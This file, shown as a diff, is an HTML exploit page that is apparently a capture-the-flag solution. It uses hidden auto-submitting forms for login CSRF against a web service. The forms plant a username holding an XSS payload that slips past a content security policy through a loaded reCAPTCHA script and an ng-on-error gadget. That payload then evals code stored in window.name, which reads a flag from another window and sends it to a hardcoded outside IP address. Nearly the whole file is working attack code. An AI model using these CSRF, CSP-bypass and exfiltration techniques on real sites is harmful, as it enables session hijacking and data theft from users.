@@ -1,0 +1,69 @@
+<!doctype html>
+<html>
+  <head>
+    <meta charset="utf-8">
+    <title>Exploit</title>
+  </head>
+  <body>
+    <h1>Exploit</h1>
+
+    <script>
+      const MY_IP   = "140.112.245.79";  // change if needed
+      const MY_PORT = 8008;
+      const TARGET  = "http://web:11202";
+      const PASSWORD = "password123";
+
+      const JS_PAYLOAD = `(async () => {
+  try {
+    console.log("payload running");
+
+    const flagWin = window.open('', 'flagwin');
+    if (!flagWin) {
+      throw new Error("Could not find flagwin");
+    }
+
+    const html = flagWin.document.documentElement.innerHTML || '';
+    const flagMatch = html.match(/flag\{[A-Za-z0-9_\\-]+\\}/);
+    const flag = flagMatch ? flagMatch[0] : 'FLAG NOT FOUND';
+    location.href = 'http://140.112.245.79:8008/flag?data=' + encodeURIComponent(flag);
+
+  } catch (e) {
+    location.href = 'http://140.112.245.79:8008/flag?data=' + encodeURIComponent(e.message);
+  }
+})();`;
+
+      window.name = JS_PAYLOAD;
+
+      const w = window.open(TARGET + "/flag", "flagwin");
+
+      function runAttack() {
+        // Register payload user
+        // document.getElementById("registerForm").submit();
+
+        setTimeout(() => {
+          document.getElementById("loginForm").submit();
+        }, 500);
+      }
+      setTimeout(runAttack, 500);
+    </script>
+
+    <!--
+      username payload:
+      </div><script src=https://www.google.com/recaptcha/about/js/main.min.js></script>
+      <img src=x ng-on-error="$e=$event.target.ownerDocument.defaultView;$e.eval($e.name)">
+      <div>{request.session[user][username]}
+    -->
+
+    <!-- CSRF register -->
+    <form id="registerForm" action="http://web:11202/register" method="POST">
+      <input type="hidden" name="username" value="&lt;/div&gt;&lt;script src=https://www.google.com/recaptcha/about/js/main.min.js&gt;&lt;/script&gt;&lt;img src=x ng-on-error=&quot;$e=$event.target.ownerDocument.defaultView;$e.eval($e.name)&quot;&gt;&lt;div&gt;{request.session[user][username]}">
+      <input type="hidden" name="password" value="password123">
+    </form>
+
+    <!-- CSRF login -->
+    <form id="loginForm" action="http://web:11202/login" method="POST">
+      <input type="hidden" name="username" value="&lt;/div&gt;&lt;script src=https://www.google.com/recaptcha/about/js/main.min.js&gt;&lt;/script&gt;&lt;img src=x ng-on-error=&quot;$e=$event.target.ownerDocument.defaultView;$e.eval($e.name)&quot;&gt;&lt;div&gt;{request.session[user][username]}">
+      <input type="hidden" name="password" value="password123">
+    </form>
+  </body>
+</html>
